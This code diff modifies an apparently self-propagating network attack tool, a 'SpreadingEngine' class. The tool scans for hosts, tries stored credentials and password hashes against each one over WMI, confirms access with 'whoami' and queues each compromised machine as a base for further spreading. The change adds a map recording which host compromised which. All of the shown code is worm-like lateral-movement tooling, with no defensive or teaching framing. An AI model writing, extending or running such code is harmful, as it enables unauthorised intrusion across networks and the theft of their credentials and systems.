@@ -21,6 +21,7 @@ class SpreadingEngine:
         self.credentials = initial_credentials
         self.compromised_hosts = set()
         self.scanned_hosts = set()
+        self.network_map = {}
         self.scanner = NmapScanner()
 
     def start(self):
@@ -45,7 +46,7 @@ class SpreadingEngine:
 
             for target in new_targets:
                 if target not in self.compromised_hosts:
-                    self.attempt_compromise(target)
+                    self.attempt_compromise(source_host, target)
 
     def find_targets(self, source_host):
         """
@@ -62,7 +63,7 @@ class SpreadingEngine:
         logger.info(f"Found {len(targets)} potential targets from {source_host}.")
         return targets
 
-    def attempt_compromise(self, target):
+    def attempt_compromise(self, source_host, target):
         """
         Attempts to compromise a single target.
         """
@@ -75,8 +76,11 @@ class SpreadingEngine:
                 executor = WmiExec(target, username, password, hashes=hashes)
                 output = executor.execute('whoami')
                 if output and "SMB Error" not in output:
-                    logger.info(f"Successfully compromised {target} with user {username}.")
+                    logger.info(f"Successfully compromised {target} with user {username} from {source_host}.")
                     self.compromised_hosts.add(target)
+                    if source_host not in self.network_map:
+                        self.network_map[source_host] = []
+                    self.network_map[source_host].append(target)
                     if target not in self.scanned_hosts:
                         self.targets_to_scan_from.append(target)
                     return
